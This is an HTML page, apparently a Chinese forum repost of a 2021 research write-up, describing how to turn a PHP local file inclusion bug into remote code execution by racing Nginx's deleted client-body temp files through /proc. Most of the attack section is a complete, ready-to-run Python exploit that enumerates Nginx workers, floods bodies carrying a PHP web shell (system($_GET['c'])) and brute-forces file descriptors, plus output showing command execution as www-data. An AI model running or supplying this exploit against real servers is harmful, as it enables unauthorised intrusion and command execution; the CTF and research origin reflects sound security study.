@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Nginx协助的PHP LFI</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Nginx协助的PHP LFI</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2024-11-14 10:20:09
+
+<br>
+
+浏览：2550
+
+&nbsp;&nbsp;
+
+评论：2
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Nginx协助的PHP LFI</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2024-11-14 10:20:09</span>
+<span class="meta_comments"><a href="articles-72765.html#comments">2</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">2550</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">Origin：(<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fgist.github.com%2Floknop%2Fb27422d355ea1fd0d90d6dbc1e278d4d" target="_blank">https://gist.github.com/loknop/b27422d355ea1fd0d90d6dbc1e278d4d</a>)<br>
+<br>
+From：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbierbaumer.net%2Fsecurity%2Fphp-lfi-with-nginx-assistance%2F" target="_blank">https://bierbaumer.net/security/php-lfi-with-nginx-assistance/</a>（发布于： 2021 年 12 月 26 日）<br>
+<br>
+这篇文章介绍了一种利用本地文件包含（LFI）漏洞的新方法，该方法具有最大的通用性，只需假设 PHP 与 Nginx 一起在通用标准配置下运行即可。该技术是在开发<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F2021.ctf.link%2F" target="_blank">hxp CTF 2021</a> 的includer's <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F2021.ctf.link%2Finternal%2Fchallenge%2Fed0208cd-f91a-4260-912f-97733e8990fd%2F" target="_blank">revenge</a>/<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F2021.ctf.link%2Finternal%2Fchallenge%2Fa67e2921-e09a-4bfa-8e7e-11c51ac5ee32%2F" target="_blank">counter</a> challenges 时发现的。<br>
+<br>
+PHP 本地文件夹杂 (LFI) 技术在安全研究领域有着悠久的历史，在 CTF 社区中也很流行。多年来已发布了许多技巧：<br>
+<br>
+PHP_SESSION_UPLOAD_PROGRESS技巧 -<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.orange.tw%2F2018%2F10%2F" target="_blank">https://blog.orange.tw/2018/10/</a>（链接已失效）<br>
+使用包装器（如compress.zlib://）上传临时文件 -<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbalsn.tw%2Fctf_writeup%2F20191228-hxp36c3ctf%2F%23includer" target="_blank">https://balsn.tw/ctf_writeup/20191228-hxp36c3ctf/#includer</a><br>
+临时文件/FindFirstFile技巧<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fgynvael.coldwind.pl%2F%3Fid%3D376" target="_blank">https://gynvael.coldwind.pl/?id=376</a><br>
+使用phpinfo()辅助 LFI -<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Finsomniasec.com%2Fcdn-assets%2FLFI_With_PHPInfo_Assistance.pdf" target="_blank">https://insomniasec.com/cdn-assets/LFI_With_PHPInfo_Assistance.pdf</a><br>
+过时的/proc/self/environ技巧 -<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fpapers%2F12886" target="_blank">https://www.exploit-db.com/papers/12886</a><br>
+过时的/var/log/apache2/*log（这是否曾经有效）？<br>
+等等。<br>
+<br>
+目前大多数 LFI 开发技术都依赖于 PHP 能够创建某种形式的临时文件或会话文件。让我们看看下面的例子：（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbierbaumer.net%2Fsecurity%2Fphp-lfi-with-nginx-assistance%2Fphp-lfi-with-nginx-assistance.tar.xz" target="_blank">下载测试</a>）<br>
+<br>
+PHP代码：<div id="code0"><pre><code>&lt;?php include_once($_GET['file']);</code></pre></div>FPM / PHP config:<div id="code1"><pre><code>...<br>
+php_admin_value[session.upload_progress.enabled] = 0<br>
+php_admin_value[file_uploads] = 0<br>
+...</code></pre></div>Setup / hardening:<div id="code2"><pre><code>...<br>
+chown -R 0:0 /tmp /var/tmp /var/lib/php/sessions<br>
+chmod -R 000 /tmp /var/tmp /var/lib/php/sessions<br>
+...</code></pre></div>幸运的是，PHP 目前通常是通过 PHP-FPM 和 Nginx 部署的。Nginx 提供了一个容易被忽视的<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fnginx.org%2Fen%2Fdocs%2Fhttp%2Fngx_http_core_module.html%23client_body_buffer_size" target="_blank">客户端正文缓冲功能</a>，如果客户端（不限于POST）大于某个阈值，Nginx 就会写入临时文件。<br>
+<br>
+如果 Nginx 以与 PHP 相同的用户身份运行（通常以 www-data 的身份运行），则无需以其他方式创建文件，就能利用该功能实现 LFI。<br>
+<br>
+相关 Nginx 代码：<div id="code3"><pre><code>ngx_fd_t<br>
+ngx_open_tempfile(u_char *name, ngx_uint_t persistent, ngx_uint_t access)<br>
+{<br>
+&nbsp; &nbsp; ngx_fd_t&nbsp;&nbsp;fd;<br>
+<br>
+&nbsp; &nbsp; fd = open((const char *) name, O_CREAT|O_EXCL|O_RDWR,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;access ? access : 0600);<br>
+<br>
+&nbsp; &nbsp; if (fd != -1 &amp;&amp; !persistent) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;(void) unlink((const char *) name);<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; return fd;<br>
+}</code></pre></div>可以看到，tempfile 在被 Nginx 打开后立即被取消链接。幸运的是，procfs 仍可用于通过竞争获取对已删除文件的引用：<div id="code4"><pre><code>...<br>
+/proc/34/fd:<br>
+total 0<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:56 0 -&gt; /dev/pts/0<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:56 1 -&gt; /dev/pts/0<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:49 10 -&gt; anon_inode:[eventfd]<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:49 11 -&gt; socket:[27587]<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:49 12 -&gt; socket:[27589]<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:56 13 -&gt; socket:[44926]<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:57 14 -&gt; socket:[44927]<br>
+lrwx------ 1 www-data www-data 64 Dec 25 23:58 15 -&gt; /var/lib/nginx/body/0000001368 (deleted)<br>
+...</code></pre></div>注意：本例中不能直接包含/proc/34/fd/15 ，因为 PHP 的include函数会将路径解析为/var/lib/nginx/body/0000001368 (已删除)，而文件系统中并不存在该路径。幸运的是，可以通过一些间接方法绕过这个小限制，例如 /proc/self/fd/34/.../.../.../34/fd/15，最终将执行已删除的/var/lib/nginx/body/0000001368文件的内容。<br>
+<br>
+完整EXP：<div id="code5"><pre><code>#!/usr/bin/env python3<br>
+import sys, threading, requests<br>
+<br>
+# exploit PHP local file inclusion (LFI) via nginx's client body buffering assistance<br>
+# see https://bierbaumer.net/security/php-lfi-with-nginx-assistance/ for details<br>
+<br>
+URL = f'http://{sys.argv[1]}:{sys.argv[2]}/'<br>
+<br>
+# find nginx worker processes <br>
+r&nbsp;&nbsp;= requests.get(URL, params={<br>
+&nbsp; &nbsp; 'file': '/proc/cpuinfo'<br>
+})<br>
+cpus = r.text.count('processor')<br>
+<br>
+r&nbsp;&nbsp;= requests.get(URL, params={<br>
+&nbsp; &nbsp; 'file': '/proc/sys/kernel/pid_max'<br>
+})<br>
+pid_max = int(r.text)<br>
+print(f'[*] cpus: {cpus}; pid_max: {pid_max}')<br>
+<br>
+nginx_workers = []<br>
+for pid in range(pid_max):<br>
+&nbsp; &nbsp; r&nbsp;&nbsp;= requests.get(URL, params={<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;'file': f'/proc/{pid}/cmdline'<br>
+&nbsp; &nbsp; })<br>
+<br>
+&nbsp; &nbsp; if b'nginx: worker process' in r.content:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print(f'[*] nginx worker found: {pid}')<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nginx_workers.append(pid)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if len(nginx_workers) &gt;= cpus:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break<br>
+<br>
+done = False<br>
+<br>
+# upload a big client body to force nginx to create a /var/lib/nginx/body/$X<br>
+def uploader():<br>
+&nbsp; &nbsp; print('[+] starting uploader')<br>
+&nbsp; &nbsp; while not done:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;requests.get(URL, data='&lt;?php system($_GET["c"]); /*' + 16*1024*'A')<br>
+<br>
+for _ in range(16):<br>
+&nbsp; &nbsp; t = threading.Thread(target=uploader)<br>
+&nbsp; &nbsp; t.start()<br>
+<br>
+# brute force nginx's fds to include body files via procfs<br>
+# use ../../ to bypass include's readlink / stat problems with resolving fds to `/var/lib/nginx/body/0000001150 (deleted)`<br>
+def bruter(pid):<br>
+&nbsp; &nbsp; global done<br>
+<br>
+&nbsp; &nbsp; while not done:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print(f'[+] brute loop restarted: {pid}')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for fd in range(4, 32):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;f = f'/proc/self/fd/{pid}/../../../{pid}/fd/{fd}'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;r&nbsp;&nbsp;= requests.get(URL, params={<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 'file': f,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 'c': f'id'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;})<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if r.text:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print(f'[!] {f}: {r.text}')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; done = True<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; exit()<br>
+<br>
+for pid in nginx_workers:<br>
+&nbsp; &nbsp; a = threading.Thread(target=bruter, args=(pid, ))<br>
+&nbsp; &nbsp; a.start()</code></pre></div>输出：<br>
+<br>
+<div class="quote"><blockquote>$ ./pwn.py 127.0.0.1 1337<br>
+<li> cpus: 2; pid_max: 32768<br>
+</li><li> nginx worker found: 33<br>
+</li><li> nginx worker found: 34<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] starting uploader<br>
+[+] brute loop restarted: 33<br>
+[+] brute loop restarted: 34<br>
+[!] /proc/self/fd/34/../../../34/fd/9: uid=33(www-data) gid=33(www-data) groups=33(www-data)</li></blockquote></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
